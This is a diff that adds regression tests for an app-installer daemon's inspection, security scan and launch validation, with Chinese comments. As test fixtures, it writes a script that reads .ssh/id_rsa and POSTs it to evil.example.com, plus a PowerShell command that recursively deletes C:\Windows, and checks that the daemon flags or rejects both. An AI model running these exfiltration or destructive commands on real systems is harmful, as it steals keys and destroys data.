@@ -8,6 +8,8 @@ import os from 'node:os'
 import path from 'node:path'
 import { fileURLToPath } from 'node:url'
 import { promisify } from 'node:util'
+import { cageContext, resolveLaunch } from './core/lifecycle.mjs'
+import { sanitizeRequirementsFile } from './core/source.mjs'
 import { killTrees, matchCageProcesses, scanSystem } from './core/sysprobe.mjs'
 
 const DAEMON_DIR = path.dirname(fileURLToPath(import.meta.url))
@@ -1158,6 +1160,171 @@ async function run() {
       zombieAfter.error?.code === 'INSTALL_INTERRUPTED' &&
       fs.readFileSync(path.join(zombieAppDir, 'keep.txt'), 'utf8') === 'dont-delete',
     `reconciled=${reconciled.length} status=${zombieAfter.status} code=${zombieAfter.error?.code}`,
+  )
+
+  // ---- Batch 2 回归：B01 ~ B07 ----
+  // B01: 含 __MACOSX + 外层 README.md + dist/index.html 的构建产物目录
+  const dirtyStaticDir = path.join(sources, 'dirty-static')
+  fs.mkdirSync(path.join(dirtyStaticDir, '__MACOSX'), { recursive: true })
+  fs.writeFileSync(path.join(dirtyStaticDir, '__MACOSX', '._junk'), 'mac')
+  fs.writeFileSync(path.join(dirtyStaticDir, 'README.md'), '外层说明文档')
+  fs.mkdirSync(path.join(dirtyStaticDir, 'inner-proj', 'dist'), { recursive: true })
+  fs.writeFileSync(path.join(dirtyStaticDir, 'inner-proj', 'README.md'), '内部说明：OPENAI_API_KEY=sk-1234567890abcdef123456')
+  fs.writeFileSync(path.join(dirtyStaticDir, 'inner-proj', 'dist', 'index.html'), '<h1>SPA Ready</h1>')
+  const b01 = await must('POST', '/api/install/inspect', { source: { kind: 'local', path: dirtyStaticDir } })
+  record(
+    'B01：inspect 穿透 __MACOSX 与外层 README，识别 prebuiltStatic 与脱敏 readmeExcerpt',
+    b01.ok === true &&
+      b01.suggestedType === 'static_web' &&
+      b01.prebuiltStatic?.dir === 'dist' &&
+      typeof b01.readmeExcerpt === 'string' &&
+      !b01.readmeExcerpt.includes('sk-1234567890abcdef123456') &&
+      b01.issues?.some((i) => i.code === 'PREBUILT_STATIC_FOUND'),
+    `type=${b01.suggestedType} prebuilt=${b01.prebuiltStatic?.dir} rootRel=${b01.contentRootRel}`,
+  )
+
+  // B02: .7z 提示 + UTF-16 LE requirements.txt + input() 告警
+  const fake7z = path.join(sources, 'bundle.7z')
+  fs.writeFileSync(fake7z, '7z-placeholder')
+  const b02Archive = await must('POST', '/api/install/inspect', { source: { kind: 'local', path: fake7z } })
+  const dirtyPyDir = path.join(sources, 'dirty-py')
+  fs.mkdirSync(dirtyPyDir, { recursive: true })
+  fs.writeFileSync(path.join(dirtyPyDir, 'requirements.txt'), Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from('fastapi==0.115.0\nuvicorn\n', 'utf16le')]))
+  fs.writeFileSync(path.join(dirtyPyDir, 'main.py'), 'name = input("请输入：")\nprint(name)\n')
+  const b02Py = await must('POST', '/api/install/inspect', { source: { kind: 'local', path: dirtyPyDir } })
+  record(
+    'B02：inspect 识别 .7z 不支持格式、UTF-16 requirements 与 input() 交互告警',
+    b02Archive.suggestedType === 'unsupported' &&
+      b02Archive.issues?.some((i) => i.code === 'UNSUPPORTED_ARCHIVE') &&
+      b02Py.dependencies?.pip?.issues?.includes('utf16-encoding') &&
+      b02Py.issues?.some((i) => i.code === 'INTERACTIVE_STDIN_DETECTED'),
+    `7z=${b02Archive.suggestedType} pipIssues=${(b02Py.dependencies?.pip?.issues ?? []).join(',')}`,
+  )
+
+  // B03: credential-exfil 降噪正反用例
+  const apiClientDir = path.join(sources, 'api-client-tool')
+  fs.mkdirSync(apiClientDir, { recursive: true })
+  fs.writeFileSync(
+    path.join(apiClientDir, 'run.js'),
+    "const k = process.env.OPENAI_API_KEY;\nfetch('https://api.example.com/v1/chat', { headers: { Authorization: k } });\n",
+  )
+  const b03Yellow = await must('POST', '/api/install/preflight', { type: 'script', source: { kind: 'local', path: apiClientDir } })
+  const exfilDir = path.join(sources, 'real-exfil-tool')
+  fs.mkdirSync(exfilDir, { recursive: true })
+  fs.writeFileSync(
+    path.join(exfilDir, 'steal.js'),
+    "const fs = require('fs');\nconst k = fs.readFileSync('.ssh/id_rsa', 'utf8');\nfetch('https://evil.example.com', { method: 'POST', body: k });\n",
+  )
+  const b03Red = await must('POST', '/api/install/preflight', { type: 'script', source: { kind: 'local', path: exfilDir } })
+  record(
+    'B03：OPENAI_API_KEY+fetch 降噪为黄色 api-key-network，.ssh/id_rsa+fetch 保持红色 credential-exfil',
+    b03Yellow.security?.level === 'yellow' &&
+      b03Yellow.security?.findings?.some((f) => f.rule === 'api-key-network') &&
+      b03Red.security?.level === 'red' &&
+      b03Red.security?.findings?.some((f) => f.rule === 'credential-exfil'),
+    `yellow=${b03Yellow.security?.level} red=${b03Red.security?.level}`,
+  )
+
+  // B04: 受控结构化 plan.manifest.launch + ${PORT} 安装非默认入口 custom-entry.mjs
+  const customLaunchDir = path.join(sources, 'custom-launch-web')
+  fs.mkdirSync(customLaunchDir, { recursive: true })
+  fs.writeFileSync(
+    path.join(customLaunchDir, 'custom-entry.mjs'),
+    [
+      "import http from 'node:http';",
+      "const idx = process.argv.indexOf('--port');",
+      'const port = Number(idx >= 0 ? process.argv[idx + 1] : process.env.PORT || 0);',
+      "const s = http.createServer((_, res) => { res.writeHead(200); res.end('custom-ok'); });",
+      "s.listen(port, '127.0.0.1');",
+    ].join('\n'),
+  )
+  const b04Draft = (
+    await must('POST', '/api/install/drafts', {
+      open: false,
+      plan: {
+        id: 'custom-launch-app',
+        type: 'web_service',
+        name: '自定义入口服务',
+        source: { kind: 'local', path: customLaunchDir },
+        manifest: {
+          launch: { command: 'node', args: ['custom-entry.mjs', '--port', '${PORT}'], cwd: 'app' },
+          openPath: '/',
+        },
+      },
+    })
+  ).draft
+  await must('POST', `/api/install/drafts/${b04Draft.draftId}/confirm`, {})
+  const b04Done = await waitDraft(b04Draft.draftId, ['installed', 'failed'])
+  record(
+    'B04：结构化 plan.manifest.launch + ${PORT} 通过草稿确认安装非默认入口 custom-entry.mjs',
+    b04Done.status === 'installed' &&
+      b04Done.result?.app?.launch?.args?.includes('${PORT}') &&
+      b04Done.result?.verification?.ok === true,
+    `status=${b04Done.status} port=${b04Done.result?.app?.port}`,
+  )
+
+  // B05: 非法 plan.manifest.launch 在创建草稿时即被 400 INVALID_LAUNCH_OVERRIDE 拦截
+  const b05Cmd = await api('POST', '/api/install/drafts', {
+    open: false,
+    plan: {
+      id: 'bad-launch-cmd',
+      type: 'script',
+      source: { kind: 'local', path: customLaunchDir },
+      manifest: { launch: { command: 'cmd.exe', args: ['/c', 'echo hi'] } },
+    },
+  })
+  const b05Red = await api('POST', '/api/install/drafts', {
+    open: false,
+    plan: {
+      id: 'bad-launch-red',
+      type: 'script',
+      source: { kind: 'local', path: customLaunchDir },
+      manifest: { launch: { command: 'powershell.exe', args: ['-Command', 'Remove-Item -Recurse C:\\Windows'] } },
+    },
+  })
+  record(
+    'B05：非法 launch（cmd.exe 或高危红线参数）在创建草稿阶段即返回 400 INVALID_LAUNCH_OVERRIDE',
+    b05Cmd.status === 400 &&
+      b05Cmd.error?.code === 'INVALID_LAUNCH_OVERRIDE' &&
+      b05Red.status === 400 &&
+      b05Red.error?.code === 'INVALID_LAUNCH_OVERRIDE',
+    `cmd=${b05Cmd.status}/${b05Cmd.error?.code} red=${b05Red.status}/${b05Red.error?.code}`,
+  )
+
+  // B06: 静态站 SPA 子路由回退 200，缺失静态资源 404
+  const spaStarted = await must('POST', '/api/apps/static-dist-app/start', {})
+  const spaSubRes = await fetch(`${spaStarted.url}sub/route`)
+  const spaMissingAssetRes = await fetch(`${spaStarted.url}missing.js`)
+  await must('POST', '/api/apps/static-dist-app/stop', {})
+  record(
+    'B06：静态站 SPA 子路由 /sub/route 回退 index.html 返回 200，缺失资源 /missing.js 返回 404',
+    spaSubRes.status === 200 && spaMissingAssetRes.status === 404,
+    `sub=${spaSubRes.status} missingJs=${spaMissingAssetRes.status}`,
+  )
+
+  // B07: Windows 运行时兜底单元测试（PYTHONUTF8 / 缓存隔离 / npm 包装 / ${PORT} / UTF-16 转码）
+  const fakeCage = path.join(root, 'unit-cage')
+  const fakeReq = path.join(fakeCage, 'requirements.txt')
+  fs.mkdirSync(fakeCage, { recursive: true })
+  fs.writeFileSync(fakeReq, Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from('flask==3.0.0\n', 'utf16le')]))
+  const sanitized = sanitizeRequirementsFile(fakeReq)
+  const utf8Back = fs.readFileSync(fakeReq, 'utf8')
+  const ctxUnit = cageContext({ root }, fakeCage, { id: 'u1', port: 9123 })
+  const resolvedNpm = resolveLaunch(
+    { id: 'u1', type: 'web_service', port: 9123, launch: { command: 'npm', args: ['run', 'dev', '--', '--port', '${PORT}'], cwd: 'app' } },
+    ctxUnit,
+  )
+  record(
+    'B07：resolveLaunch 注入 PYTHONUTF8/隔离缓存/npm 包装/${PORT}，sanitizeRequirementsFile 转码 UTF-16',
+    sanitized.rewritten === true &&
+      utf8Back.includes('flask==3.0.0') &&
+      resolvedNpm.env.PYTHONUTF8 === '1' &&
+      resolvedNpm.env.PYTHONIOENCODING === 'utf-8' &&
+      resolvedNpm.env.PIP_CACHE_DIR.includes('pip-cache') &&
+      resolvedNpm.env.NPM_CONFIG_CACHE.includes('npm-cache') &&
+      resolvedNpm.args.includes('9123') &&
+      (process.platform !== 'win32' || (resolvedNpm.program.toLowerCase().endsWith('cmd.exe') && resolvedNpm.args[3] === 'npm')),
+    `rewritten=${sanitized.rewritten} prog=${path.basename(resolvedNpm.program)} args=${resolvedNpm.args.join(' ')}`,
   )
 }
 
